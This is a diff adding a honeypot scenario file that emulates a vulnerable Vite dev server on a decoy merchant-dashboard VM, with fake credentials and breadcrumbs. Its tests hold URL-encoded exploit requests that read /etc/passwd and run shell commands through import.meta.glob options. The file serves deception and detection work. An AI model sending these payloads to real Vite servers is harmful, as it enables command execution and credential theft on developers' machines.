@@ -1,0 +1,172 @@
+# Vite dev server: CVE-2026-140097 (GHSA-p4f5-76q4-ffq7). The front-end developer's Ubuntu 22.04
+# Azure VM runs the merchant dashboard (React) with `npm run dev -- --host`, Vite 7.3.7 on Node 22,
+# and no server.allowedHosts. The __vite-browser-external:<suffix> and __vite-optional-peer-dep:
+# <suffix> virtual modules put the suffix into a template literal, so import(...) in it widens the
+# fs allow list and import.meta.glob options run as code in the dev server: commands run as the
+# developer in the project folder.
+#
+# The emulation evaluates nothing: it reads the options expression, takes child_process and fs calls
+# with literal arguments, and runs commands in the shell emulator on this host (the parser sandbox).
+# An obfuscated payload gets the "not static" error, the Worker sink is blind, and a reverse shell
+# fails as the persona's egress says. Older Vite CVEs (2025-30208, -31125, -31486, -32395, -46565,
+# -58751, -62522) are answered as 7.3.7 answers them.
+#
+# Where the attacker meets it: the dev host's port 5173 through an ssh tunnel (bwpadmin on
+# bwp-db01, whose pg_hba.conf names this host), or on the tarpit's own address with -plugin-listen
+# vite=ADDR (a NAT port-forward). recordings/ are the lab's exchanges (NNN.req as sent, NNN.resp as Vite 7.3.7
+# answered; recordings/lab/ the lab host's own files), which internal/vite's replay test replays;
+# the core answers the app's own files (site below) from them and the rest from the emulation.
+#
+# GATED: the persona does not enable it. Replies outside the recordings (transforms of other project
+# files, more error variants) are emulated from Vite's source, not recorded; see the README notes.
+name: vite-dev-server
+category: web-service
+delay:
+  base: {1: 0.2, 2: 0.4, 3: 0.5, 4: 0.6}
+  growth: {1: 0.1, 2: 0.2, 3: 0.25, 4: 0.3}
+stage_map:
+  vite.probe: 0
+  vite.exploit: 1
+  vite.command: 2
+  vite.discover: 3
+  vite.lateral: 4
+hosts:
+  - hostname: bwp-fe-dev01
+    addr: 10.20.5.24
+    kernel: 6.8.0-1021-azure
+    uptime_days: 9
+    users:
+      - {name: azureuser, uid: 1000, gid: 1000, gecos: "", home: /home/azureuser, shell: /bin/bash, groups: [adm, dialout, cdrom, floppy, audio, dip, video, plugdev, netdev, lxd]}
+    groups:
+      - {name: azureuser, gid: 1000}
+    ssh_login: {azureuser: "${issued:ssh:azureuser@bwp-fe-dev01}"}
+    umask: "0002"
+    dirs: [/home/azureuser/.ssh, /home/azureuser/.npm, /home/azureuser/.npm/_cacache, /home/azureuser/merchant-dashboard/node_modules/@esbuild/linux-x64/bin]
+    bins:
+      /usr/bin/node: 121374248
+      /usr/lib/node_modules/npm/bin/npm-cli.js: 54
+      /home/azureuser/merchant-dashboard/node_modules/@esbuild/linux-x64/bin/esbuild: 10584248
+    meta:
+      /home/azureuser/.ssh: "0700 azureuser azureuser"
+      /home/azureuser/.ssh/config: "0600 azureuser azureuser"
+      /home/azureuser/.bash_history: "0600 azureuser azureuser"
+      /home/azureuser/merchant-dashboard/.env: "0664 azureuser azureuser"
+    # in tmux since the last reboot: npm, the script's shell, Vite's node process and its esbuild service
+    procs:
+      - {pid: 1187, ppid: 1, user: azureuser, cmd: "tmux new -s dash"}
+      - {pid: 1188, ppid: 1187, user: azureuser, cmd: "-bash"}
+      - {pid: 1342, ppid: 1188, user: azureuser, cmd: "npm run dev -- --host"}
+      - {pid: 1355, ppid: 1342, user: azureuser, cmd: "sh -c vite --host"}
+      - {pid: 1356, ppid: 1355, user: azureuser, cmd: "node /home/azureuser/merchant-dashboard/node_modules/.bin/vite --host"}
+      - {pid: 1368, ppid: 1356, user: azureuser, cmd: "/home/azureuser/merchant-dashboard/node_modules/@esbuild/linux-x64/bin/esbuild --service=0.28.2 --ping"}
+    listen:
+      - {proto: tcp6, local: "[::]:5173", pid: 1356, prog: node}
+    files:
+      # not committed (.gitignore); the proxy's key and the seed script's database
+      /home/azureuser/merchant-dashboard/.env: |
+        PAYMENTS_API_URL=http://10.20.4.10:30080
+        PAYMENTS_API_KEY=${issued:payments-api:merchant-dashboard-dev}
+        # scripts/seed-summary.mjs reads prod (read only, k.haddad says it's fine)
+        DATABASE_URL=postgresql://postgres:${issued:postgres:postgres}@bwp-db01.corp.brindlewoodpay.example:5432/bwpay
+        # bwp-deploy app, for az cli in scripts/
+        AZURE_TENANT_ID=5c1e3a4b-8d2f-4e6a-9b17-2f0c6d8e4a31
+        AZURE_CLIENT_ID=d3f8a1c6-72e4-4b9a-a05d-6c1e9f3b7a28
+        AZURE_CLIENT_SECRET=${issued:entra-app:d3f8a1c6-72e4-4b9a-a05d-6c1e9f3b7a28}
+      /home/azureuser/.ssh/config: |
+        Host db01
+            HostName bwp-db01.corp.brindlewoodpay.example
+            User bwpadmin
+      /home/azureuser/.bash_history: |
+        sudo apt update
+        curl -fsSL https://deb.nodesource.com/setup_22.x -o nodesource_setup.sh
+        sudo -E bash nodesource_setup.sh
+        sudo apt install -y nodejs
+        node -v
+        git clone git@bwp-git:web/merchant-dashboard.git
+        cd merchant-dashboard
+        npm install
+        vi .env
+        npm run dev
+        npm run dev -- --host
+        tmux new -s dash
+        tmux a -t dash
+        git pull
+        npm install
+        tmux a -t dash
+trees:
+  - {from: project, host: bwp-fe-dev01, to: /home/azureuser/merchant-dashboard, owner: azureuser, verbatim: [package-lock.json]}
+  # the clone's .git/config (git cannot track a path named .git, so it is its own tree)
+  - {from: gitdir, host: bwp-fe-dev01, to: /home/azureuser/merchant-dashboard/.git, owner: azureuser}
+# the dev server: its modules answer on it (match.listener: vite); ssh -L reaches it on the host's
+# port, -plugin-listen vite=ADDR on an address of the tarpit's own
+services:
+  - {name: vite, engine: vite, host: bwp-fe-dev01, ports: [5173]}
+crumbs:
+  bwp-db01:
+    /etc/postgresql/16/main/pg_hba.conf: |
+      host    bwpay           postgres        10.20.5.24/32           scram-sha-256
+modules:
+  - name: dev-server
+    cve: CVE-2026-140097
+    match: {listener: vite, path_regex: '^'}
+    trigger: vite
+    cost_per_mb: 1
+    respond:
+      kind: vite
+      vite:
+        user: azureuser
+        root: /home/azureuser/merchant-dashboard
+        node: v22.23.5
+        recorded_token: Z4qttZabxw0G
+        deps: {react: "/node_modules/.vite/deps/react.js?v=98095c38"}
+        identity: {"/@vite/client": client}
+        site:
+          /index.html: recordings/001-index-html.resp
+          /@vite/client: recordings/002-vite-client.resp
+          /src/main.jsx: recordings/003-src-main-jsx.resp
+          /src/App.jsx: recordings/004-src-app-jsx.resp
+          /src/api.js: recordings/005-src-api-js.resp
+          /src/index.css: recordings/006-src-index-css.resp
+          /src/App.css: recordings/007-src-app-css.resp
+          /src/App.css#direct: recordings/034-src-app-css-text-css.resp
+          /src/App.jsx?raw: recordings/035-src-app-raw.resp
+          /@react-refresh: recordings/008-react-refresh.resp
+          /node_modules/vite/dist/client/env.mjs: recordings/009-vite-env.resp
+          /node_modules/.vite/deps/react_jsx-dev-runtime.js?v=98095c38: recordings/010-dep-react-jsx-dev-runtime-js.resp
+          /node_modules/.vite/deps/react.js?v=98095c38: recordings/011-dep-react-js.resp
+          /node_modules/.vite/deps/react-dom_client.js?v=f52f395c: recordings/012-dep-react-dom-client-js.resp
+          /vite.config.js: recordings/100-vite-config-js.resp
+tests:
+  - name: the app as a browser loads it
+    steps:
+      - request: {listener: vite, path: /, header: {Accept: "text/html"}}
+        expect: {status: 200, contains: ['<script type="module" src="/@vite/client"></script>'], header: {Content-Type: text/html, Etag: W/}, stage: 0}
+      - request: {listener: vite, path: /@vite/client}
+        expect: {status: 200, contains: ['const wsToken = "'], not_contains: [Z4qttZabxw0G], header: {Content-Type: text/javascript}}
+      - request: {listener: vite, path: /src/main.jsx}
+        expect: {status: 200, contains: ['/node_modules/.vite/deps/react.js?v=98095c38']}
+  - name: names are checked, files outside the root are not served
+    steps:
+      - request: {listener: vite, path: /, header: {Host: "bwp-fe-dev01:5173"}}
+        expect: {status: 403, body_equals: "Blocked request. This host (\"bwp-fe-dev01\") is not allowed.\nTo allow this host, add \"bwp-fe-dev01\" to `server.allowedHosts` in vite.config.js."}
+      - request: {listener: vite, path: '/@fs/etc/passwd?raw'}
+        expect: {status: 403, contains: [is outside of Vite serving allow list], stage: 1} # a traversal attempt (the older CVEs)
+      - request: {listener: vite, path: /.env}
+        expect: {status: 403, not_contains: [DATABASE_URL]}
+  - name: an import in the virtual module's suffix widens the allow list
+    steps:
+      - request: {listener: vite, path: '/@id/__vite-browser-external:x$%7Bimport(%22/etc/passwd%22)%7D'}
+        expect: {status: 200, stage: 1}
+      - request: {listener: vite, path: '/@fs/etc/passwd?raw'}
+        expect: {status: 200, contains: ['azureuser:x:1000:1000:'], stage: 1}
+  - name: glob options run commands as the developer in the project
+    steps:
+      - request: {listener: vite, path: '/@id/__vite-browser-external:y$%7Bimport.meta.glob(%22/src/*.jsx%22,%7Bquery:Function%60return%20process.getBuiltinModule(%22child_process%22).execSync(%22id;pwd%22).toString().trim()%60%60%60%7D)%7D/z'}
+        # two lines of output: the query has a line break, which import analysis cannot resolve (as recorded)
+        expect: {status: 500, contains: ['uid=1000(azureuser) gid=1000(azureuser)', '\n/home/azureuser/merchant-dashboard\"'], stage: 2}
+      - request: {listener: vite, path: '/@id/__vite-browser-external:y$%7Bimport.meta.glob(%22/src/*.jsx%22,%7Bquery:Function%60return%20process.getBuiltinModule(%22child_process%22).execSync(%22grep%20-c%20postgresql%20.env%22).toString().trim()%60%60%60%7D)%7D/z'}
+        expect: {status: 200, contains: ['/src/App.jsx?1'], not_contains: ['${issued']}
+  - name: an obfuscated payload is not run
+    steps:
+      - request: {listener: vite, path: '/@id/__vite-browser-external:y$%7Bimport.meta.glob(%22/src/*.jsx%22,%7Bquery:Function%60return%20process%5B%22getBuiltin%22%2B%22Module%22%5D(%22child_process%22).execSync(%22id%22)%60%60%60%7D)%7D/z'}
+        expect: {status: 500, not_contains: ['uid=1000']}
